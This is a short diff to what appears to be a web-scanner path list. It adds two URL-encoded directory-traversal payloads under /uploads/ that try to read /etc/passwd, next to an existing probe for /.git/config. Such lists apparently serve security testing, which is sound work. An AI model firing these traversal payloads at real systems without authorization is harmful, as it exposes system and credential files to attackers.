@@ -1,2 +1,4 @@
 /{{to_lower(rand_text_alpha(8))}}
 /.git/config
+/uploads/..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
